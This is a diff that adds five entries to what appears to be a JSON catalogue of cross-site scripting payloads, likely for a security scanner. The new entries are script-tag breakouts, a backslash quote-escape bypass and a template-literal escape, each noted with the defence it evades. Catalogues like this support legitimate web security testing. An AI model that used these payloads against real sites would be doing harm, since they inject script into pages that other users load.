@@ -15051,6 +15051,61 @@
       "confidence": "high",
       "payload": "<input onafterprint=alert(1) value=abc>",
       "note": "long-tail interaction event (final dispatchable batch)"
+    },
+    {
+      "id": "js-009",
+      "context": "script_string_sq",
+      "tags": [
+        "breakout",
+        "quote-free"
+      ],
+      "confidence": "high",
+      "payload": "</script><script>alert(1)</script>",
+      "note": "Close script element without quotes (survives quote escaping/stripping)"
+    },
+    {
+      "id": "js-010",
+      "context": "script_string_sq",
+      "tags": [
+        "breakout",
+        "backslash"
+      ],
+      "confidence": "high",
+      "payload": "\\';alert(1)//",
+      "note": "Leading backslash neutralises server quote escaping"
+    },
+    {
+      "id": "js-011",
+      "context": "script_string_dq",
+      "tags": [
+        "breakout",
+        "quote-free"
+      ],
+      "confidence": "high",
+      "payload": "</script><script>alert(1)</script>",
+      "note": "Close script element without quotes (survives quote escaping/stripping)"
+    },
+    {
+      "id": "tpl-008",
+      "context": "script_template",
+      "tags": [
+        "breakout",
+        "quote-free"
+      ],
+      "confidence": "high",
+      "payload": "</script><script>alert(1)</script>",
+      "note": "Close script element without quotes (survives quote escaping/stripping)"
+    },
+    {
+      "id": "tpl-009",
+      "context": "script_template",
+      "tags": [
+        "breakout",
+        "backtick"
+      ],
+      "confidence": "high",
+      "payload": "`;alert(1)//",
+      "note": "Close template literal then execute; quote-only escaping leaves it intact"
     }
   ],
   "polyglots": [
